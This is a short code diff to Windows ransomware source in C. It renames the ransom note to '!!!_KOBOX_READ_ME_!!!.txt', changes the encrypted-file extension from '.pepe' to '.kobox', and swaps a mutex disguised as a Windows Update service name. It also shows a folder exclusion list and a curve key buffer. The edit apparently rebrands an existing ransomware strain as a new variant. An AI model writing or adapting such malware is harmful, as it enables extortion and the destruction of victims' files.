@@ -25,7 +25,7 @@
 #pragma comment(linker, "/ENTRY:entry")
 #pragma comment(linker, "/MERGE:.rdata=.text")
 
-#define NOTE_FILE_NAME L"HOW_TO_RECOVER_FILES.txt"
+#define NOTE_FILE_NAME L"!!!_KOBOX_READ_ME_!!!.txt"
 static BOOL _prefix_ci(LPCWSTR a, LPCWSTR b, int n) {
     for (int i = 0; i < n; i++) {
         WCHAR x = a[i], y = b[i];
@@ -41,9 +41,9 @@ static const WCHAR* black[] = { L"Windows", L"Windows.old", L"Tor Browser", L"In
 
 static BYTE m_priv[32] = "curvpatternxxxxxxxxxxxxxxxxxxxx";
 
-#define VERSION_MUTEX "WUService_7b21c9"
+#define VERSION_MUTEX "WUService_2f91ad"
 
-#define RANSOM_EXT L".pepe"
+#define RANSOM_EXT L".kobox"
 #define RANSOM_EXT_LEN (sizeof(RANSOM_EXT)/sizeof(WCHAR) - 1)
 
 #define CONST_BLOCK_PLUS 0x100000
